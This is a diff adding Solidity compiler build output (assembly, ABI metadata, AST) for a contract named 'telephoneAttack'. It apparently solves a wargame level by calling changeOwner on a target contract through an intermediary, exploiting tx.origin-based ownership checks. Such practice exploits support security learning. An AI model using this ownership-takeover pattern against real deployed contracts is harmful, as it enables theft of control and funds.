+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH",
+									"value": "0"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "CODECOPY"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH",
+									"value": "0"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "RETURN"
+								}
+							],
+							".data": {
+								"0": {
+									".auxdata": "a2646970667358221220156938782ce2204f643d7c5a88b9df04b00e5007ad78832e6c091cd93ce1507864736f6c63430006000033",
+									".code": [
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "80"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "40"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "MSTORE"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "4"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "CALLDATASIZE"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "LT"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH [tag]",
+											"value": "1"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "CALLDATALOAD"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "E0"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "SHR"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "DUP1"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "48EB76EE"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "EQ"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH [tag]",
+											"value": "2"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "DUP1"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "D018DB3E"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "EQ"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH [tag]",
+											"value": "3"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "tag",
+											"value": "1"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "DUP1"
+										},
+										{
+											"begin": 133,
+											"end": 383,
+											"name": "REVERT"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "tag",
+											"value": "2"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "CALLVALUE"
+										},
+										{
+											"begin": 8,
+											"end": 17,
+											"name": "DUP1"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "PUSH [tag]",
+											"value": "4"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 30,
+											"end": 31,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 27,
+											"end": 28,
+											"name": "DUP1"
+										},
+										{
+											"begin": 20,
+											"end": 32,
+											"name": "REVERT"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "tag",
+											"value": "4"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "POP"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH [tag]",
+											"value": "5"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH [tag]",
+											"value": "6"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "JUMP",
+											"value": "[in]"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "tag",
+											"value": "5"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "40"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "MLOAD"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP3"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "AND"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "AND"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP2"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "MSTORE"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "20"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "ADD"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP2"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "POP"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "POP"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "40"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "MLOAD"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP2"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SUB"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "RETURN"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "tag",
+											"value": "3"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "PUSH [tag]",
+											"value": "7"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "PUSH",
+											"value": "4"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "DUP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "CALLDATASIZE"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SUB"
+										},
+										{
+											"begin": 13,
+											"end": 15,
+											"name": "PUSH",
+											"value": "20"
+										},
+										{
+											"begin": 8,
+											"end": 11,
+											"name": "DUP2"
+										},
+										{
+											"begin": 5,
+											"end": 16,
+											"name": "LT"
+										},
+										{
+											"begin": 2,
+											"end": 4,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 2,
+											"end": 4,
+											"name": "PUSH [tag]",
+											"value": "8"
+										},
+										{
+											"begin": 2,
+											"end": 4,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 29,
+											"end": 30,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 26,
+											"end": 27,
+											"name": "DUP1"
+										},
+										{
+											"begin": 19,
+											"end": 31,
+											"name": "REVERT"
+										},
+										{
+											"begin": 2,
+											"end": 4,
+											"name": "tag",
+											"value": "8"
+										},
+										{
+											"begin": 2,
+											"end": 4,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "DUP2"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "ADD"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "DUP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "DUP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "CALLDATALOAD"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "AND"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "PUSH",
+											"value": "20"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "ADD"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP3"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP2"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "POP"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "POP"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "POP"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "PUSH [tag]",
+											"value": "9"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "JUMP",
+											"value": "[in]"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "tag",
+											"value": "7"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "STOP"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "tag",
+											"value": "6"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SLOAD"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "100"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "EXP"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DIV"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "AND"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "DUP2"
+										},
+										{
+											"begin": 163,
+											"end": 187,
+											"name": "JUMP",
+											"value": "[out]"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "tag",
+											"value": "9"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 340,
+											"end": 347,
+											"name": "DUP1"
+										},
+										{
+											"begin": 329,
+											"end": 360,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 329,
+											"end": 360,
+											"name": "AND"
+										},
+										{
+											"begin": 329,
+											"end": 360,
+											"name": "PUSH",
+											"value": "A6F9DAE1"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "DUP1"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "SLOAD"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "PUSH",
+											"value": "100"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "EXP"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "SWAP1"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "DIV"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 361,
+											"end": 369,
+											"name": "AND"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "40"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "MLOAD"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP3"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "FFFFFFFF"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "AND"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "E0"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "SHL"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP2"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "MSTORE"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "4"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "ADD"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP1"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP3"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "AND"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "AND"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP2"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "MSTORE"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "20"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "ADD"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "SWAP2"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "40"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "MLOAD"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP1"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP4"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "SUB"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP2"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP8"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "DUP1"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "EXTCODESIZE"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 8,
+											"end": 17,
+											"name": "DUP1"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "PUSH [tag]",
+											"value": "11"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 30,
+											"end": 31,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 27,
+											"end": 28,
+											"name": "DUP1"
+										},
+										{
+											"begin": 20,
+											"end": 32,
+											"name": "REVERT"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "tag",
+											"value": "11"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "GAS"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "CALL"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 8,
+											"end": 17,
+											"name": "DUP1"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "ISZERO"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "PUSH [tag]",
+											"value": "13"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPI"
+										},
+										{
+											"begin": 45,
+											"end": 61,
+											"name": "RETURNDATASIZE"
+										},
+										{
+											"begin": 42,
+											"end": 43,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 39,
+											"end": 40,
+											"name": "DUP1"
+										},
+										{
+											"begin": 24,
+											"end": 62,
+											"name": "RETURNDATACOPY"
+										},
+										{
+											"begin": 77,
+											"end": 93,
+											"name": "RETURNDATASIZE"
+										},
+										{
+											"begin": 74,
+											"end": 75,
+											"name": "PUSH",
+											"value": "0"
+										},
+										{
+											"begin": 67,
+											"end": 94,
+											"name": "REVERT"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "tag",
+											"value": "13"
+										},
+										{
+											"begin": 5,
+											"end": 7,
+											"name": "JUMPDEST"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 329,
+											"end": 370,
+											"name": "POP"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "POP"
+										},
+										{
+											"begin": 272,
+											"end": 377,
+											"name": "JUMP",
+											"value": "[out]"
+										}
+									]
+								}
+							}
+						},
+						"methodIdentifiers": {
+							"attack(address)": "d018db3e",
+							"attacker()": "48eb76ee"
+						}
+					},
+					"metadata": "{\"compiler\":{\"version\":\"0.6.0+commit.26b70077\"},\"language\":\"Solidity\",\"output\":{\"abi\":[{\"inputs\":[{\"internalType\":\"address\",\"name\":\"_attacker\",\"type\":\"address\"}],\"stateMutability\":\"nonpayable\",\"type\":\"constructor\"},{\"inputs\":[{\"internalType\":\"address\",\"name\":\"_target\",\"type\":\"address\"}],\"name\":\"attack\",\"outputs\":[],\"stateMutability\":\"payable\",\"type\":\"function\"},{\"inputs\":[],\"name\":\"attacker\",\"outputs\":[{\"internalType\":\"address\",\"name\":\"\",\"type\":\"address\"}],\"stateMutability\":\"view\",\"type\":\"function\"}],\"devdoc\":{\"methods\":{}},\"userdoc\":{\"methods\":{}}},\"settings\":{\"compilationTarget\":{\"contracts/Telephone/telephoneAttack.sol\":\"telephoneAttack\"},\"evmVersion\":\"istanbul\",\"libraries\":{},\"metadata\":{\"bytecodeHash\":\"ipfs\"},\"optimizer\":{\"enabled\":false,\"runs\":200},\"remappings\":[]},\"sources\":{\"contracts/Telephone/telephoneAttack.sol\":{\"keccak256\":\"0x8885b0291e72919455ebb574afbba6077f4bdba65d88f501646b82f0641ad8e1\",\"urls\":[\"bzz-raw://787fbd1853f864bf76d9aed496318c959bb0d892af9ee811c1ed811f87c50deb\",\"dweb:/ipfs/QmfLmNL7TGbaF1Hj6LnN5ijsj3eTMx9anaG9YHrPM9JuLR\"]}},\"version\":1}",
+					"storageLayout": {
+						"storage": [
+							{
+								"astId": 9,
+								"contract": "contracts/Telephone/telephoneAttack.sol:telephoneAttack",
+								"label": "attacker",
+								"offset": 0,
+								"slot": "0",
+								"type": "t_address"
+							}
+						],
+						"types": {
+							"t_address": {
+								"encoding": "inplace",
+								"label": "address",
+								"numberOfBytes": "20"
+							}
+						}
+					},
+					"userdoc": {
+						"methods": {}
+					}
+				}
+			}
+		},
+		"sources": {
+			"contracts/Telephone/telephoneAttack.sol": {
+				"ast": {
+					"absolutePath": "contracts/Telephone/telephoneAttack.sol",
+					"exportedSymbols": {
+						"ITelephone": [
+							7
+						],
+						"telephoneAttack": [
+							33
+						]
+					},
+					"id": 34,
+					"nodeType": "SourceUnit",
+					"nodes": [
+						{
+							"id": 1,
+							"literals": [
+								"solidity",
+								"^",
+								"0.6",
+								".0"
+							],
+							"nodeType": "PragmaDirective",
+							"src": "32:23:0"
+						},
+						{
+							"abstract": false,
+							"baseContracts": [],
+							"contractDependencies": [],
+							"contractKind": "interface",
+							"documentation": null,
+							"fullyImplemented": false,
+							"id": 7,
+							"linearizedBaseContracts": [
+								7
+							],
+							"name": "ITelephone",
+							"nodeType": "ContractDefinition",
+							"nodes": [
+								{
+									"body": null,
+									"documentation": null,
+									"functionSelector": "a6f9dae1",
+									"id": 6,
+									"implemented": false,
+									"kind": "function",
+									"modifiers": [],
+									"name": "changeOwner",
+									"nodeType": "FunctionDefinition",
+									"overrides": null,
+									"parameters": {
+										"id": 4,
+										"nodeType": "ParameterList",
+										"parameters": [
+											{
+												"constant": false,
+												"id": 3,
+												"name": "_owner",
+												"nodeType": "VariableDeclaration",
+												"overrides": null,
+												"scope": 6,
+												"src": "105:14:0",
+												"stateVariable": false,
+												"storageLocation": "default",
+												"typeDescriptions": {
+													"typeIdentifier": "t_address",
+													"typeString": "address"
+												},
+												"typeName": {
+													"id": 2,
+													"name": "address",
+													"nodeType": "ElementaryTypeName",
+													"src": "105:7:0",
+													"stateMutability": "nonpayable",
+													"typeDescriptions": {
+														"typeIdentifier": "t_address",
+														"typeString": "address"
+													}
+												},
+												"value": null,
+												"visibility": "internal"
+											}
+										],
+										"src": "104:16:0"
+									},
+									"returnParameters": {
+										"id": 5,
+										"nodeType": "ParameterList",
+										"parameters": [],
+										"src": "129:0:0"
+									},
+									"scope": 7,
+									"src": "84:46:0",
+									"stateMutability": "nonpayable",
+									"virtual": false,
+									"visibility": "external"
+								}
+							],
+							"scope": 34,
+							"src": "57:75:0"
+						},
+						{
+							"abstract": false,
+							"baseContracts": [],
+							"contractDependencies": [],
+							"contractKind": "contract",
+							"documentation": null,
+							"fullyImplemented": true,
+							"id": 33,
+							"linearizedBaseContracts": [
+								33
+							],
+							"name": "telephoneAttack",
+							"nodeType": "ContractDefinition",
+							"nodes": [
+								{
+									"constant": false,
+									"functionSelector": "48eb76ee",
+									"id": 9,
+									"name": "attacker",
+									"nodeType": "VariableDeclaration",
+									"overrides": null,
+									"scope": 33,
+									"src": "163:24:0",
+									"stateVariable": true,
+									"storageLocation": "default",
+									"typeDescriptions": {
+										"typeIdentifier": "t_address",
+										"typeString": "address"
+									},
+									"typeName": {
+										"id": 8,
+										"name": "address",
+										"nodeType": "ElementaryTypeName",
+										"src": "163:7:0",
+										"stateMutability": "nonpayable",
+										"typeDescriptions": {
+											"typeIdentifier": "t_address",
+											"typeString": "address"
+										}
+									},
+									"value": null,
+									"visibility": "public"
+								},
+								{
+									"body": {
+										"id": 18,
+										"nodeType": "Block",
+										"src": "232:35:0",
+										"statements": [
+											{
+												"expression": {
+													"argumentTypes": null,
+													"id": 16,
+													"isConstant": false,
+													"isLValue": false,
+													"isPure": false,
+													"lValueRequested": false,
+													"leftHandSide": {
+														"argumentTypes": null,
+														"id": 14,
+														"name": "attacker",
+														"nodeType": "Identifier",
+														"overloadedDeclarations": [],
+														"referencedDeclaration": 9,
+														"src": "242:8:0",
+														"typeDescriptions": {
+															"typeIdentifier": "t_address",
+															"typeString": "address"
+														}
+													},
+													"nodeType": "Assignment",
+													"operator": "=",
+													"rightHandSide": {
+														"argumentTypes": null,
+														"id": 15,
+														"name": "_attacker",
+														"nodeType": "Identifier",
+														"overloadedDeclarations": [],
+														"referencedDeclaration": 11,
+														"src": "251:9:0",
+														"typeDescriptions": {
+															"typeIdentifier": "t_address",
+															"typeString": "address"
+														}
+													},
+													"src": "242:18:0",
+													"typeDescriptions": {
+														"typeIdentifier": "t_address",
+														"typeString": "address"
+													}
+												},
+												"id": 17,
+												"nodeType": "ExpressionStatement",
+												"src": "242:18:0"
+											}
+										]
+									},
+									"documentation": null,
+									"id": 19,
+									"implemented": true,
+									"kind": "constructor",
+									"modifiers": [],
+									"name": "",
+									"nodeType": "FunctionDefinition",
+									"overrides": null,
+									"parameters": {
+										"id": 12,
+										"nodeType": "ParameterList",
+										"parameters": [
+											{
+												"constant": false,
+												"id": 11,
+												"name": "_attacker",
+												"nodeType": "VariableDeclaration",
+												"overrides": null,
+												"scope": 19,
+												"src": "207:17:0",
+												"stateVariable": false,
+												"storageLocation": "default",
+												"typeDescriptions": {
+													"typeIdentifier": "t_address",
+													"typeString": "address"
+												},
+												"typeName": {
+													"id": 10,
+													"name": "address",
+													"nodeType": "ElementaryTypeName",
+													"src": "207:7:0",
+													"stateMutability": "nonpayable",
+													"typeDescriptions": {
+														"typeIdentifier": "t_address",
+														"typeString": "address"
+													}
+												},
+												"value": null,
+												"visibility": "internal"
+											}
+										],
+										"src": "205:20:0"
+									},
+									"returnParameters": {
+										"id": 13,
+										"nodeType": "ParameterList",
+										"parameters": [],
+										"src": "232:0:0"
+									},
+									"scope": 33,
+									"src": "194:73:0",
+									"stateMutability": "nonpayable",
+									"virtual": false,
+									"visibility": "public"
+								},
+								{
+									"body": {
+										"id": 31,
+										"nodeType": "Block",
+										"src": "319:58:0",
+										"statements": [
+											{
+												"expression": {
+													"argumentTypes": null,
+													"arguments": [
+														{
+															"argumentTypes": null,
+															"id": 28,
+															"name": "attacker",
+															"nodeType": "Identifier",
+															"overloadedDeclarations": [],
+															"referencedDeclaration": 9,
+															"src": "361:8:0",
+															"typeDescriptions": {
+																"typeIdentifier": "t_address",
+																"typeString": "address"
+															}
+														}
+													],
+													"expression": {
+														"argumentTypes": [
+															{
+																"typeIdentifier": "t_address",
+																"typeString": "address"
+															}
+														],
+														"expression": {
+															"argumentTypes": null,
+															"arguments": [
+																{
+																	"argumentTypes": null,
+																	"id": 25,
+																	"name": "_target",
+																	"nodeType": "Identifier",
+																	"overloadedDeclarations": [],
+																	"referencedDeclaration": 21,
+																	"src": "340:7:0",
+																	"typeDescriptions": {
+																		"typeIdentifier": "t_address",
+																		"typeString": "address"
+																	}
+																}
+															],
+															"expression": {
+																"argumentTypes": [
+																	{
+																		"typeIdentifier": "t_address",
+																		"typeString": "address"
+																	}
+																],
+																"id": 24,
+																"name": "ITelephone",
+																"nodeType": "Identifier",
+																"overloadedDeclarations": [],
+																"referencedDeclaration": 7,
+																"src": "329:10:0",
+																"typeDescriptions": {
+																	"typeIdentifier": "t_type$_t_contract$_ITelephone_$7_$",
+																	"typeString": "type(contract ITelephone)"
+																}
+															},
+															"id": 26,
+															"isConstant": false,
+															"isLValue": false,
+															"isPure": false,
+															"kind": "typeConversion",
+															"lValueRequested": false,
+															"names": [],
+															"nodeType": "FunctionCall",
+															"src": "329:19:0",
+															"tryCall": false,
+															"typeDescriptions": {
+																"typeIdentifier": "t_contract$_ITelephone_$7",
+																"typeString": "contract ITelephone"
+															}
+														},
+														"id": 27,
+														"isConstant": false,
+														"isLValue": false,
+														"isPure": false,
+														"lValueRequested": false,
+														"memberName": "changeOwner",
+														"nodeType": "MemberAccess",
+														"referencedDeclaration": 6,
+														"src": "329:31:0",
+														"typeDescriptions": {
+															"typeIdentifier": "t_function_external_nonpayable$_t_address_$returns$__$",
+															"typeString": "function (address) external"
+														}
+													},
+													"id": 29,
+													"isConstant": false,
+													"isLValue": false,
+													"isPure": false,
+													"kind": "functionCall",
+													"lValueRequested": false,
+													"names": [],
+													"nodeType": "FunctionCall",
+													"src": "329:41:0",
+													"tryCall": false,
+													"typeDescriptions": {
+														"typeIdentifier": "t_tuple$__$",
+														"typeString": "tuple()"
+													}
+												},
+												"id": 30,
+												"nodeType": "ExpressionStatement",
+												"src": "329:41:0"
+											}
+										]
+									},
+									"documentation": null,
+									"functionSelector": "d018db3e",
+									"id": 32,
+									"implemented": true,
+									"kind": "function",
+									"modifiers": [],
+									"name": "attack",
+									"nodeType": "FunctionDefinition",
+									"overrides": null,
+									"parameters": {
+										"id": 22,
+										"nodeType": "ParameterList",
+										"parameters": [
+											{
+												"constant": false,
+												"id": 21,
+												"name": "_target",
+												"nodeType": "VariableDeclaration",
+												"overrides": null,
+												"scope": 32,
+												"src": "288:15:0",
+												"stateVariable": false,
+												"storageLocation": "default",
+												"typeDescriptions": {
+													"typeIdentifier": "t_address",
+													"typeString": "address"
+												},
+												"typeName": {
+													"id": 20,
+													"name": "address",
+													"nodeType": "ElementaryTypeName",
+													"src": "288:7:0",
+													"stateMutability": "nonpayable",
+													"typeDescriptions": {
+														"typeIdentifier": "t_address",
+														"typeString": "address"
+													}
+												},
+												"value": null,
+												"visibility": "internal"
+											}
+										],
+										"src": "287:17:0"
+									},
+									"returnParameters": {
+										"id": 23,
+										"nodeType": "ParameterList",
+										"parameters": [],
+										"src": "319:0:0"
+									},
+									"scope": 33,
+									"src": "272:105:0",
+									"stateMutability": "payable",
+									"virtual": false,
+									"visibility": "public"
